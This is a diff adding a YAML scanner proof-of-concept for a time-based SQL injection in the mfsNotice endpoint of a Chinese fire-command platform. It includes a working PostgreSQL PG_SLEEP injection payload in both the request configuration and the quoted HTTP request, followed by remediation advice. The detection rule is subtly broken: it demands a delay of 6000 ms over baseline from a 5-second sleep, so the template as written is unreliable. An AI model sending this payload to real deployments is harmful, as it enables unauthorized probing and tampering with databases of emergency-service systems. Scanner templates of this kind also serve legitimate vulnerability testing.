@@ -1,0 +1,75 @@
+Id:
+VulnIde: 'vuln-Tss-0184-3'
+Name: '天维尔消防智能指挥平台 mfsNotice SQL注入漏洞.poc'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/twms-service-mfs/mfsNotice/page'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {"currentPage":1,"pageSize":19,"query":{"gsdwid":"1f95b3ec41464ee8b8f223cc41847930')AND 5803=(SELECT 5803 FROM 15)) AND ('dudesuite'='dudesuite"},"hgubmt748n4":"="}
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: POST
+    Url: '/twms-service-mfs/mfsNotice/page'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {"currentPage":1,"pageSize":19,"query":{"gsdwid":"1f95b3ec41464ee8b8f223cc41847930')AND 5803=(SELECT 5803 FROM PG_SLEEP(5)) AND ('dudesuite'='dudesuite"},"hgubmt748n4":"="}
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】天维尔消防智能指挥平台 mfsNotice SQL注入漏洞
+
+  更新时间：2024-04-23
+
+  漏洞编号：
+
+  漏洞说明：天维尔消防智能指挥平台mfsNotice接口处存在SQL注入漏洞，恶意攻击者可能会利用此漏洞修改数据库中的数据，例如添加、删除或修改记录，导致数据损坏或丢失。
+
+  漏洞特征：
+
+  验证脚本：HTTP
+
+
+  POST /twms-service-mfs/mfsNotice/page HTTP/1.1
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Content-Type: application/json
+
+  {"currentPage":1,"pageSize":19,"query":{"gsdwid":"1f95b3ec41464ee8b8f223cc41847930')AND 5803=(SELECT 5803 FROM PG_SLEEP(5)) AND ('dudesuite'='dudesuite"},"hgubmt748n4":"="}
+
+  响应代码特征：999
+
+  响应内容特征：
+
+  上传文件定位：
+
+  验证文件来源：公众号：渗透安全HackTwo
+  【判定依据（耗时基线）】第二步带延时 payload（`PG_SLEEP(5)`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-3128）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
